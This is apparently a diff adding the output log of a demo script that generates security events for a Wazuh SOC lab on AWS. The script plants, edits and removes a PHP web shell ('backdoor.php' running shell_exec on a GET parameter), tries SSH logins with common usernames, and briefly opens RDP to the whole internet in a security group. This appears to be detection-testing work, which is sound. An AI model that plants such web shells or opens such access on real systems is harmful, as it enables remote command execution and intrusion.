@@ -1,0 +1,24 @@
+### 08-demo-eventos.sh  2026-11-27 22:32:31  región=us-east-1
+== FIM: aparece, cambia y desaparece un archivo sospechoso
+$ ssh -i /home/tony/.ssh/soc-wazuh-kp.pem -o StrictHostKeyChecking=accept-new ec2-user@13.220.174.137 sudo sh -c 'echo "<?php echo shell_exec(\$_GET[\"c\"]); ?>" > /var/www/html/backdoor.php'
+$ ssh -i /home/tony/.ssh/soc-wazuh-kp.pem -o StrictHostKeyChecking=accept-new ec2-user@13.220.174.137 sudo sh -c 'echo "// modificado" >> /var/www/html/backdoor.php'
+$ ssh -i /home/tony/.ssh/soc-wazuh-kp.pem -o StrictHostKeyChecking=accept-new ec2-user@13.220.174.137 sudo rm -f /var/www/html/backdoor.php
+== Fuerza bruta SSH
+admin@13.220.174.137: Permission denied (publickey,gssapi-keyex,gssapi-with-mic).
+root@13.220.174.137: Permission denied (publickey,gssapi-keyex,gssapi-with-mic).
+oracle@13.220.174.137: Permission denied (publickey,gssapi-keyex,gssapi-with-mic).
+test@13.220.174.137: Permission denied (publickey,gssapi-keyex,gssapi-with-mic).
+ubuntu@13.220.174.137: Permission denied (publickey,gssapi-keyex,gssapi-with-mic).
+postgres@13.220.174.137: Permission denied (publickey,gssapi-keyex,gssapi-with-mic).
+ftpuser@13.220.174.137: Permission denied (publickey,gssapi-keyex,gssapi-with-mic).
+guest@13.220.174.137: Permission denied (publickey,gssapi-keyex,gssapi-with-mic).
+git@13.220.174.137: Permission denied (publickey,gssapi-keyex,gssapi-with-mic).
+deploy@13.220.174.137: Permission denied (publickey,gssapi-keyex,gssapi-with-mic).
+== Cambio administrativo en AWS (CloudTrail)
+$ aws ec2 create-security-group --group-name soc-demo-video --description demo video --vpc-id vpc-095aea57d8c63cce4 --query GroupId --output text
+$ aws ec2 authorize-security-group-ingress --group-id sg-0ccee1cc570474170 --protocol tcp --port 3389 --cidr 0.0.0.0/0
+$ aws ec2 delete-security-group --group-id sg-0ccee1cc570474170
+{
+    "Return": true,
+    "GroupId": "sg-0ccee1cc570474170"
+}
